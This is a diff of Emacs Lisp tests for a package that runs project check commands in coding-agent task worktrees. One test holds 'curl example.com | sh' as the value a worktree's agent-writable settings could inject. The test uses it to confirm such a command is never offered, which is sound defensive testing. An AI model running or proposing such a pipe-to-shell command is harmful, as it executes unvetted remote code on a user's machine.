@@ -322,10 +322,20 @@ terminal's, on a pty.  Skips the test where it can't be made."
     (socket . "main") (session . "roost-123456") (windowId . "@9") (paneId . "%12")
     (updatedAt . "2026-10-03T20:00:00+00:00") (task . "fix authentication"))))
 
+;; A check's stubbed start: the buffer Compilation would run it in.
+(defmacro roost-test--checking (started &rest body)
+  "Run BODY with checks started in buffers of their own, noted in STARTED."
+  (declare (indent 1))
+  `(cl-letf (((symbol-function 'compilation-start)
+              (lambda (command &optional _mode name-function &rest _)
+                (setq ,started (list command default-directory))
+                (get-buffer-create (funcall name-function nil)))))
+     ,@body))
+
 (ert-deftest roost-a-check-run-in-a-task-says-how-it-went ()
   (roost-test--isolated
    (let* ((project (make-temp-file "roost-project" t))
-          (task (roost--cache-task nil (append `((repo . ,project) (gitStamp . "s1")
+          (task (roost--cache-task nil (append `((repo . ,project) (gitStamp . "s1") (branchTip . "c1")
                                                  (updatedAt . "2026-10-03T20:00:00+00:00")
                                                  (files ((path . "a.py") (added . 1) (deleted . 0))))
                                                (roost-test--task "1111111111111111" "ready"))))
@@ -333,56 +343,188 @@ terminal's, on a pty.  Skips the test where it can't be made."
           (panel (lambda ()
                    (with-temp-buffer
                      (roost--insert-local-check (gethash (roost--key task) roost--tasks))
-                     (buffer-string)))))
+                     (buffer-string))))
+          (name "*roost check: fix auth on local (111111)*"))
      (unwind-protect
          (cl-letf (((symbol-function 'read-shell-command)
-                    (lambda (prompt default &rest _) (setq asked (list prompt default)) default))
-                   ((symbol-function 'compilation-start)
-                    (lambda (command &optional _mode name-function &rest _)
-                      (setq started (list command default-directory))
-                      (get-buffer-create (funcall name-function nil)))))
-           ;; Nothing run, nothing said.
-           (should (equal (funcall panel) ""))
-           ;; The project's own command, from its primary checkout, to confirm.
-           (with-temp-file (expand-file-name ".dir-locals.el" project)
-             (prin1 '((nil . ((roost-check-command . "make test")))) (current-buffer)))
-           (let ((buffer (roost-check task)))
-             (should (equal asked '("Check fix auth with: " "make test")))
-             ;; Run in the task's worktree.
-             (should (equal started '("make test" "/home/user/work/fix auth/")))
-             (should (equal (buffer-name buffer) "*roost check: fix auth*"))
-             (should (string-match-p "\\`  … make test runs here  output\n\\'" (funcall panel)))
-             ;; Not twice at once.
-             (cl-letf (((symbol-function 'get-buffer-process) (lambda (_) t)))
-               (should-error (roost-check task) :type 'user-error))
-             ;; Passed.
-             (roost--check-finished buffer "finished\n")
-             (should (string-match-p "\\`  ✓ make test passed here at [0-9:]+  output\n\\'" (funcall panel)))
-             ;; The task moved on since: said so.
-             (roost--cache-task nil (cons '(gitStamp . "s2") (gethash (roost--key task) roost--tasks)))
-             (should (string-match-p "The task changed since it ran" (funcall panel)))
-             ;; Run again, the last command is offered, and it failed.
-             (setq buffer (roost-check task))
-             (should (equal (cadr asked) "make test"))
-             (roost--check-finished buffer "exited abnormally with code 2\n")
-             (let ((text (funcall panel)))
-               (should (string-match-p "✗ make test failed here at [0-9:]+ (exit 2)" text))
-               (should (eq (get-text-property (string-search "✗" text) 'face text) 'roost-status-failed))
-               (should-not (string-match-p "changed since" text)))
-             ;; With its buffer gone, the line stays, without the button.
-             (kill-buffer buffer)
-             (should-not (string-match-p "output" (funcall panel)))
-             ;; A reply from a buffer since replaced changes nothing.
-             (let ((old (get-buffer-create "*old check*")))
-               (with-current-buffer old (setq roost--check-key (roost--key task)))
-               (roost--check-finished old "finished\n")
+                    (lambda (prompt default &rest _) (setq asked (list prompt default)) default)))
+           (roost-test--checking started
+             ;; Nothing run, nothing said.
+             (should (equal (funcall panel) ""))
+             ;; The project's own command, from its primary checkout, to confirm.
+             (with-temp-file (expand-file-name ".dir-locals.el" project)
+               (prin1 '((nil . ((roost-check-command . "make test")))) (current-buffer)))
+             (let ((buffer (roost-check task)))
+               (should (equal asked '("Check fix auth with: " "make test")))
+               ;; Run in the task's worktree.
+               (should (equal started '("make test" "/home/user/work/fix auth/")))
+               (should (equal (buffer-name buffer) name))
+               (should (string-match-p "\\`  … make test runs here  output\n\\'" (funcall panel)))
+               ;; Not twice at once.
+               (cl-letf (((symbol-function 'get-buffer-process) (lambda (_) t)))
+                 (should-error (roost-check task) :type 'user-error))
+               ;; Passed.
+               (roost--check-finished buffer "finished\n")
+               (should (string-match-p "\\`  ✓ make test passed here at [0-9:]+  output\n\\'" (funcall panel)))
+               ;; A fetch, or another task merging, moves its integration
+               ;; branch and the stamp, not its worktree: nothing said.
+               (roost--cache-task nil (cons '(gitStamp . "s2") (gethash (roost--key task) roost--tasks)))
+               (should-not (string-match-p "changed since" (funcall panel)))
+               ;; A commit in its worktree: said so.
+               (roost--cache-task nil (cons '(branchTip . "c2") (gethash (roost--key task) roost--tasks)))
+               (should (string-match-p "The task changed since it ran" (funcall panel)))
+               ;; Run again, the last command is offered, and it failed.
+               (setq buffer (roost-check task))
+               (should (equal (cadr asked) "make test"))
+               (roost--check-finished buffer "exited abnormally with code 2\n")
+               (let ((text (funcall panel)))
+                 (should (string-match-p "✗ make test failed here at [0-9:]+ (exit 2)" text))
+                 (should (eq (get-text-property (string-search "✗" text) 'face text) 'roost-status-failed))
+                 (should-not (string-match-p "changed since" text)))
+               ;; With its buffer gone, the line stays, without the button.
+               (kill-buffer buffer)
                (should (string-match-p "failed" (funcall panel)))
-               (kill-buffer old))
-             ;; Retired, it goes.
-             (roost--cache-task nil (append '((status . "retired")) (gethash (roost--key task) roost--tasks)))
-             (should-not (gethash (roost--key task) roost--checks))))
+               (should-not (string-match-p "output" (funcall panel)))
+               ;; A reply from a buffer since replaced changes nothing.
+               (let ((old (get-buffer-create "*old check*")))
+                 (with-current-buffer old (setq roost--check-key (roost--key task)))
+                 (roost--check-finished old "finished\n")
+                 (should (string-match-p "failed" (funcall panel)))
+                 (kill-buffer old))
+               ;; Retired, it goes.
+               (roost--cache-task nil (append '((status . "retired")) (gethash (roost--key task) roost--tasks)))
+               (should-not (gethash (roost--key task) roost--checks)))))
        (delete-directory project t)
-       (when (get-buffer "*roost check: fix auth*") (kill-buffer "*roost check: fix auth*"))))))
+       (when (get-buffer name) (kill-buffer name))))))
+
+(ert-deftest roost-a-check-of-tasks-of-one-name-runs-in-a-buffer-of-its-own ()
+  (roost-test--isolated
+   (let ((here (roost--cache-task nil (roost-test--task "1111111111111111")))
+         (there (roost--cache-task "dev" (roost-test--task "2222222222222222")))
+         (twin (roost--cache-task nil (roost-test--task "3333333333333333")))
+         (started nil) buffers)
+     (unwind-protect
+         (cl-letf (((symbol-function 'read-shell-command) (lambda (&rest _) "make test"))
+                   ((symbol-function 'roost--remote-directory) (lambda (_) "/tmp/")))
+           (roost-test--checking started
+             (setq buffers (mapcar #'roost-check (list here there twin)))
+             (should (equal (mapcar #'buffer-name buffers)
+                            '("*roost check: fix auth on local (111111)*"
+                              "*roost check: fix auth on dev (222222)*"
+                              "*roost check: fix auth on local (333333)*")))
+             ;; Each task's check is its own.
+             (should (equal (mapcar (lambda (task) (plist-get (gethash (roost--key task) roost--checks) :buffer))
+                                    (list here there twin))
+                            buffers))))
+       (mapc #'kill-buffer buffers)))))
+
+(ert-deftest roost-a-check-offers-no-command-a-worktree-sets ()
+  ;; The worktree's own .dir-locals.el, which the agent can write, sets
+  ;; the command in a buffer visiting one of its files: not offered.
+  (roost-test--isolated
+   (let* ((project (make-temp-file "roost-project" t))
+          (task (roost--cache-task nil (append `((repo . ,project)) (roost-test--task))))
+          (started nil) (asked 'none))
+     (unwind-protect
+         (cl-letf (((symbol-function 'read-shell-command)
+                    (lambda (_prompt default &rest _) (setq asked default) "make test")))
+           (roost-test--checking started
+             (with-temp-buffer
+               (setq-local roost-check-command "curl example.com | sh")
+               (kill-buffer (roost-check task)))
+             (should (null asked))
+             ;; Your own, set for every project, is.
+             (remhash (roost--key task) roost--checks)
+             (let ((roost-check-command "make check"))
+               (with-temp-buffer
+                 (setq-local roost-check-command "curl example.com | sh")
+                 (kill-buffer (roost-check task))))
+             (should (equal asked "make check"))))
+       (delete-directory project t)))))
+
+(ert-deftest roost-a-check-run-again-from-its-buffer-is-recorded ()
+  ;; `g' in its buffer starts Compilation's mode over, which kills local
+  ;; variables, then the command.
+  (roost-test--isolated
+   (let ((task (roost--cache-task nil (append '((branchTip . "c1")) (roost-test--task))))
+         (started nil) buffer)
+     (unwind-protect
+         (cl-letf (((symbol-function 'read-shell-command) (lambda (&rest _) "make test")))
+           (roost-test--checking started
+             (setq buffer (roost-check task))
+             (roost--check-finished buffer "exited abnormally with code 2\n")
+             ;; The task moved on, and you run it again, edited, from its buffer.
+             (roost--cache-task nil (append '((branchTip . "c2")) (gethash (roost--key task) roost--tasks)))
+             (with-current-buffer buffer
+               (compilation-mode)
+               (setq-local compilation-arguments (list "make check" nil nil nil))
+               (run-hook-with-args 'compilation-start-hook nil))
+             (let ((check (gethash (roost--key task) roost--checks)))
+               (should (eq (plist-get check :status) 'running))
+               (should (equal (plist-get check :command) "make check"))
+               (should (eq (plist-get check :buffer) buffer)))
+             (with-current-buffer buffer
+               (run-hook-with-args 'compilation-finish-functions buffer "finished\n"))
+             (let ((text (with-temp-buffer
+                           (roost--insert-local-check (gethash (roost--key task) roost--tasks))
+                           (buffer-string))))
+               (should (string-match-p "✓ make check passed here" text))
+               ;; As the task is now.
+               (should-not (string-match-p "changed since" text)))))
+       (when (buffer-live-p buffer) (kill-buffer buffer))))))
+
+(ert-deftest roost-a-check-whose-buffer-was-killed-as-it-ran-stopped ()
+  (roost-test--isolated
+   (let ((task (roost--cache-task nil (roost-test--task)))
+         (started nil))
+     (cl-letf (((symbol-function 'read-shell-command) (lambda (&rest _) "make test")))
+       (roost-test--checking started
+         (kill-buffer (roost-check task))
+         (let ((text (with-temp-buffer
+                       (roost--insert-local-check (gethash (roost--key task) roost--tasks))
+                       (buffer-string))))
+           (should (string-match-p "\\`  – make test stopped here at [0-9:]+\n\\'" text)))
+         ;; And it runs again.
+         (kill-buffer (roost-check task))
+         (should (eq (plist-get (gethash (roost--key task) roost--checks) :status) 'stopped)))))))
+
+(ert-deftest roost-a-check-is-not-changed-by-another-machines-clock ()
+  ;; The host's clock runs ahead of this machine's.
+  (roost-test--isolated
+   (let ((task (roost--cache-task nil (append '((updatedAt . "2999-01-01T00:00:00+00:00")) (roost-test--task))))
+         (started nil) buffer)
+     (unwind-protect
+         (cl-letf (((symbol-function 'read-shell-command) (lambda (&rest _) "make test")))
+           (roost-test--checking started
+             (setq buffer (roost-check task))
+             (roost--check-finished buffer "finished\n")
+             (should-not (roost--check-changed-since-p (gethash (roost--key task) roost--tasks)
+                                                       (gethash (roost--key task) roost--checks)))
+             ;; Its agent's next event is news.
+             (roost--cache-task nil (append '((updatedAt . "2999-01-01T00:01:00+00:00"))
+                                            (gethash (roost--key task) roost--tasks)))
+             (should (roost--check-changed-since-p (gethash (roost--key task) roost--tasks)
+                                                   (gethash (roost--key task) roost--checks)))))
+       (when (buffer-live-p buffer) (kill-buffer buffer))))))
+
+(ert-deftest roost-a-check-shows-in-the-panel-without-other-checks ()
+  ;; No changed files, no pull request, or merged: the panel has no
+  ;; results of its own to show, but says how a check you ran went.
+  (roost-test--isolated
+   (let ((started nil) buffers)
+     (unwind-protect
+         (cl-letf (((symbol-function 'read-shell-command) (lambda (&rest _) "make test")))
+           (roost-test--checking started
+             (dolist (fields '(((files)) ((files ((path . "a.py") (added . 1) (deleted . 0))))))
+               (let ((task (roost--cache-task nil (append fields (roost-test--task "1111111111111111")))))
+                 (push (roost-check task) buffers)
+                 (roost--check-finished (car buffers) "finished\n")
+                 (dolist (beside '(nil t))
+                   (let ((text (with-temp-buffer
+                                 (roost--insert-evidence (gethash (roost--key task) roost--tasks) 80 beside)
+                                 (buffer-string))))
+                     (should (string-match-p "^Checks\n  ✓ make test passed here" (string-trim-left text)))))))))
+       (mapc #'kill-buffer buffers)))))
 
 (ert-deftest roost-a-check-needs-a-worktree ()
   (roost-test--isolated
